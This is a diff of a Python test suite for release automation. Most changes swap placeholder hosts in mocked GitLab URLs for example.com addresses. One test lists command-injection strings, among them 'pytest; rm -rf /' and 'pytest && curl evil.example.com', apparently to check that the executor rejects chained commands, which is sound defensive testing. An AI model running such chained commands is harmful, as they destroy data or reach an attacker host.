@@ -25,7 +25,7 @@ from tests.test_core import make_cfg
 GIT_BASE = [
     "git",
     "-c", "user.name=test-bot",
-    "-c", "user.email=test-bot@example.test",
+    "-c", "user.email=test-bot@example.com",
     "-c", "commit.gpgsign=false",
     "-c", "core.autocrlf=false",
 ]
@@ -278,7 +278,7 @@ class ReleaseLifecycleEndToEndTests(ReleaseBareCase):
         }, revision=2)
 
         with mock.patch.object(gitlab_ops, "gitlab_client", return_value=fake_gl), \
-                mock.patch.object(gitlab_ops, "wait_mr_pipeline", return_value=("success", "https://gl/p/1")):
+                mock.patch.object(gitlab_ops, "wait_mr_pipeline", return_value=("success", "https://gl.example.com/p/1")):
             build_res, _, _ = self.executor().execute(build_ctx)
 
         self.assertTrue(build_res["passed"])
@@ -322,7 +322,7 @@ class ReleaseLifecycleEndToEndTests(ReleaseBareCase):
         # 6) RELEASE_ROLLBACK -> git revert -m 1 推送 rollback/ji-12/<ts>，建快速 MR 合并并打 rollback/JI-12 tag
         fake_gl_rb = mock.MagicMock()
         fake_gl_rb.get.return_value = []
-        fake_gl_rb.post.return_value = {"iid": 99, "web_url": "https://gl/mr/99"}
+        fake_gl_rb.post.return_value = {"iid": 99, "web_url": "https://gl.example.com/mr/99"}
         rb_ctx, _ = self.make_ctx("RELEASE_ROLLBACK", {
             "repo": self._repo_dict(),
             "baseRef": "main",
@@ -775,7 +775,7 @@ class ReleaseCommandInjectionAndBuildTagSecurityTests(ReleaseBareCase):
         ctx, _ = self.make_ctx("RELEASE_RESOLVE", {})
         dangerous_cmds = [
             "pytest; rm -rf /",
-            "pytest && curl evil.example",
+            "pytest && curl evil.example.com",
             "pytest || id",
             "pytest | tee out.log",
             "pytest > /tmp/pwned",
